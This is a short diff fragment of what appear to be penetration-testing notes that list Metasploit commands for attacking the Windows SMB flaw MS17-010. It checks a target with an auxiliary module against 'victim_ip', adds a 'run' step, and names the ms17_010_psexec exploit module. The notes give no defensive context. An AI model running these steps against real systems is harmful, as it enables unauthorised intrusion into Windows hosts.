@@ -9,6 +9,7 @@
 Check how success-rate
 * use auxiliary/admin/smb/ms17_010_command
 * set RHOSTS victim_ip
+* run
 
 Exploit
 * use windows/smb/ms17_010_psexec
